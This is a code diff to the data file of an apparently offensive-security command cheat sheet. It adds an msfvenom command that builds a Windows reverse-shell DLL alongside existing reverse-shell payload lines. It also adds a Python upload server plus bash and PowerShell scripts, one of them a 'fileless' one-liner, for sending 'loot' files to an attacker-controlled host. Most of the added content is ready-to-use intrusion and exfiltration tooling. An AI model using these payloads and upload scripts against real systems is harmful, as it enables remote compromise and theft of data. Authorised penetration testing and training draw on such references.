@@ -181,7 +181,10 @@ msfvenom -p windows/x64/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f exe
 msfvenom -p windows/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f exe > shellx86.exe
 
 # 3. Generate a .dll file for Windows (x64)
-msfvenom -p windows/x64/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f dll -o file.dll`,
+msfvenom -p windows/x64/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f dll -o file.dll
+
+# 4. Generate a .dll file for Windows (x86)
+msfvenom -p windows/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f dll -o file.dll`,
                 "highlight": bash,
                 "shorttag": "msfvenom shell + dll - 32 bit/ 64 bit"
             },
@@ -1454,6 +1457,268 @@ copy Z:\\{filepath} {newfilename}`,
                 "highlight": powershell,
                 "shorttag": "PowerShell"
             },
+        ],
+        "File-upload and download": [
+            {
+                "title": "Python3 upload server",
+                "platform": "linux",
+                "command": `#!/usr/bin/env python3
+"""
+Simple file upload server (stdlib only).
+Saves uploaded files to the current working directory.
+
+Usage:
+    python3 upload_server.py [port]
+
+Default port: 8000
+
+Accepted upload methods:
+    curl -F "file=@myfile.txt" http://host:8000/          # multipart POST
+    curl -T myfile.txt         http://host:8000/          # PUT (filename from URL)
+    curl --data-binary @myfile.txt \\
+         -H "X-Filename: myfile.txt" http://host:8000/    # raw POST
+"""
+import os
+import re
+import sys
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+from pathlib import Path
+
+UPLOAD_DIR = Path.cwd()
+CHUNK = 64 * 1024
+
+
+def safe_filename(name: str) -> str:
+    """Strip path components and dangerous characters."""
+    name = os.path.basename(name or "")
+    name = name.replace("\x00", "").replace("/", "_").replace("\\\\", "_")
+    return name or "upload.bin"
+
+
+class UploadHandler(BaseHTTPRequestHandler):
+    server_version = "UploadServer/1.0"
+
+    def _send(self, code: int, msg: str):
+        body = (msg + "\\n").encode()
+        self.send_response(code)
+        self.send_header("Content-Type", "text/plain; charset=utf-8")
+        self.send_header("Content-Length", str(len(body)))
+        self.end_headers()
+        self.wfile.write(body)
+
+    def do_GET(self):
+        self._send(200,
+            "POST a file with one of:\\n"
+            "  curl -F 'file=@path' http://HOST:PORT/\\n"
+            "  curl -T path         http://HOST:PORT/\\n"
+            "  curl --data-binary @path -H 'X-Filename: name' http://HOST:PORT/\\n"
+        )
+
+    def do_PUT(self):
+        filename = safe_filename(self.path.lstrip("/"))
+        self._save_stream(filename)
+
+    def do_POST(self):
+        ctype = self.headers.get("Content-Type", "")
+        if ctype.startswith("multipart/form-data"):
+            self._handle_multipart(ctype)
+        else:
+            filename = safe_filename(self.headers.get("X-Filename", "upload.bin"))
+            self._save_stream(filename)
+
+    def _save_stream(self, filename: str):
+        length = int(self.headers.get("Content-Length", 0) or 0)
+        dest = UPLOAD_DIR / filename
+        written = 0
+        try:
+            with open(dest, "wb") as f:
+                remaining = length
+                while remaining > 0:
+                    chunk = self.rfile.read(min(CHUNK, remaining))
+                    if not chunk:
+                        break
+                    f.write(chunk)
+                    remaining -= len(chunk)
+                    written += len(chunk)
+        except OSError as e:
+            self._send(500, f"write failed: {e}")
+            return
+        self._send(200, f"saved {dest} ({written} bytes)")
+
+    def _handle_multipart(self, ctype: str):
+        m = re.search(r"boundary=([^;]+)", ctype)
+        if not m:
+            self._send(400, "missing multipart boundary")
+            return
+        boundary = m.group(1).strip().strip('"').encode()
+
+        length = int(self.headers.get("Content-Length", 0) or 0)
+        if length <= 0:
+            self._send(411, "content-length required")
+            return
+
+        data = self.rfile.read(length)
+        delim = b"--" + boundary
+        parts = data.split(delim)
+
+        saved = []
+        for part in parts:
+            part = part.strip(b"\\r\\n")
+            if not part or part == b"--":
+                continue
+            sep = part.find(b"\\r\\n\\r\\n")
+            if sep < 0:
+                continue
+            headers_raw = part[:sep].decode("utf-8", errors="replace")
+            body = part[sep + 4:]
+            if body.endswith(b"\\r\\n"):
+                body = body[:-2]
+
+            fm = re.search(r'filename="([^"]*)"', headers_raw)
+            if not fm:
+                continue
+            filename = safe_filename(fm.group(1))
+
+            dest = UPLOAD_DIR / filename
+            try:
+                with open(dest, "wb") as f:
+                    f.write(body)
+                saved.append(f"{dest} ({len(body)} bytes)")
+            except OSError as e:
+                self._send(500, f"write failed: {e}")
+                return
+
+        if not saved:
+            self._send(400, "no file field found in multipart body")
+        else:
+            self._send(200, "saved:\\n  " + "\\n  ".join(saved))
+
+    def log_message(self, fmt, *args):
+        sys.stderr.write("[%s] %s - %s\\n" % (
+            self.log_date_time_string(), self.address_string(), fmt % args))
+
+
+def main():
+    port = int(sys.argv[1]) if len(sys.argv) > 1 else 8000
+    server = ThreadingHTTPServer(("0.0.0.0", port), UploadHandler)
+    print(f"[+] upload server listening on 0.0.0.0:{port}")
+    print(f"[+] saving uploads to {UPLOAD_DIR}")
+    print(f"[+] Ctrl+C to stop")
+    try:
+        server.serve_forever()
+    except KeyboardInterrupt:
+        print("\\n[+] stopping")
+        server.server_close()
+
+
+if __name__ == "__main__":
+    main()`,
+                "highlight": "language-python",
+                "shorttag": "python3 upload server"
+            },
+            {
+                "title": "Linux - upload file",
+                "platform": "Linux",
+                "command": `#!/usr/bin/env bash
+# Upload a file to the URL handled by upload_server.py
+#
+# Usage:  ./upload.sh <file> <url>
+# Example: ./upload.sh loot.zip http://10.10.14.5:8000/
+#
+# Alternatives (without this wrapper):
+#   curl -F "file=@loot.zip" http://host:8000/
+#   curl -T loot.zip         http://host:8000/
+#   curl --data-binary @loot.zip -H "X-Filename: loot.zip" http://host:8000/
+
+set -eu
+
+if [ $# -lt 2 ]; then
+    echo "Usage: $0 <file> <url>" >&2
+    exit 1
+fi
+
+FILE="$1"
+URL="$2"
+
+if [ ! -f "$FILE" ]; then
+    echo "[-] file not found: $FILE" >&2
+    exit 1
+fi
+
+echo "[+] uploading $FILE -> $URL"
+curl -sS --fail -F "file=@\$\{FILE\}" "$URL"`,
+                "highlight": "language-bash",
+                "shorttag": "Linux - upload file"
+            },
+            {
+                "title": "Windows - upload file",
+                "platform": "Windows",
+                "command": `<#
+.SYNOPSIS
+    Upload a file to the URL handled by upload_server.py.
+
+.EXAMPLE
+    .\\upload.ps1 loot.zip http://10.10.14.5:8000/
+
+.NOTES
+    Builds multipart/form-data manually so it runs on Windows PowerShell 5.1
+    and PowerShell 7+ without depending on curl.exe.
+
+    Handy one-liner when you can't drop a script (fileless):
+        iwr -Uri http://HOST:PORT/loot.zip -Method Put -InFile C:\\path\\loot.zip
+    (This hits the server's PUT handler instead of multipart POST.)
+#>
+param(
+    [Parameter(Mandatory=$true, Position=0)][string]$File,
+    [Parameter(Mandatory=$true, Position=1)][string]$Url
+)
+
+$ErrorActionPreference = 'Stop'
+
+if (-not (Test-Path -LiteralPath $File -PathType Leaf)) {
+    Write-Host "[-] file not found: $File" -ForegroundColor Red
+    exit 1
+}
+
+$item      = Get-Item -LiteralPath $File
+$fileName  = $item.Name
+$fileBytes = [System.IO.File]::ReadAllBytes($item.FullName)
+
+Write-Host "[+] uploading $fileName ($($fileBytes.Length) bytes) -> $Url"
+
+# Build multipart body as bytes so binary files survive intact
+$boundary = [System.Guid]::NewGuid().ToString()
+$LF       = "\`r\`n"
+$enc      = [System.Text.Encoding]::UTF8
+
+$header = $enc.GetBytes(
+    "--$boundary$LF" +
+    "Content-Disposition: form-data; name=\`"file\`"; filename=\`"$fileName\`"$LF" +
+    "Content-Type: application/octet-stream$LF$LF"
+)
+$footer = $enc.GetBytes("$LF--$boundary--$LF")
+
+$ms = New-Object System.IO.MemoryStream
+$ms.Write($header,    0, $header.Length)
+$ms.Write($fileBytes, 0, $fileBytes.Length)
+$ms.Write($footer,    0, $footer.Length)
+$body = $ms.ToArray()
+$ms.Dispose()
+
+try {
+    $resp = Invoke-WebRequest -Uri $Url \`
+                              -Method Post \`
+                              -ContentType "multipart/form-data; boundary=$boundary" \`
+                              -Body $body \`
+                              -UseBasicParsing
+    Write-Host $resp.Content
+} catch {
+    Write-Host "[-] upload failed: $($_.Exception.Message)" -ForegroundColor Red
+    exit 1
+}`,
+                "highlight": "language-powershell",
+                "shorttag": "Windows - upload file"
+            }
         ],
         "tips & tricks": [
             {
